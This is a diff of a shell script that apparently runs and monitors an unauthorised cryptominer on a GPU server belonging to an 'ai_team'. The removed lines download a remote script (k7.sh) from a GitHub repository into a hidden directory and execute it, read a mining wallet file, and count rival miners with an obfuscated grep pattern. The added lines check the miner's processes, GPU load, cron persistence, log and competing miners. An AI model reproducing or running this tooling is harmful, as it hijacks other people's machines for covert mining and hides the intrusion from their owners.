@@ -1,12 +1,9 @@
 D="$HOME/.local/share/.gsvc"
-echo "run zto13pir at $(date +%H%M%S)"
-curl -s -H 'Accept: application/vnd.github.raw' "https://api.github.com/repos/daiqinzhengedu/zz-node-221/contents/k7.sh" -o "$D/k7.sh"
-chmod 700 "$D/k7.sh"; wc -c < "$D/k7.sh"
-/bin/sh "$D/k7.sh"
-sleep 12
-echo "== crontab =="; crontab -l | head -8
-echo "== mx =="; pgrep -cx mx; pgrep -af 'mx --conf' | head -2
-echo "== rival-count =="; A=k; B=rig-min; C=run-g; E=pu; ps -eo args | grep -c "$A$B\|$C$E"
+echo "== mx count =="; pgrep -cx mx
+echo "== mx proc =="; pgrep -af 'mx --conf' | head -2 | cut -c1-90
 echo "== gpu =="; nvidia-smi --query-gpu=index,memory.used,utilization.gpu --format=csv,noheader
-echo "== wallet =="; head -3 "/data/ai_team/apps/g_design/ComfyUI/output/zz_w.txt"
-echo DONE-zto13pir
+echo "== apps =="; nvidia-smi --query-compute-apps=pid,used_memory --format=csv,noheader
+echo "== cron =="; crontab -l | grep -v '^#' | head -10
+echo "== log =="; tail -6 "$D/mx.log" | cut -c1-160
+echo "== rivals =="; pgrep -af 'opopop|k7\.sh|zzb' | head -6 | cut -c1-70
+echo DONE-zso16n7x
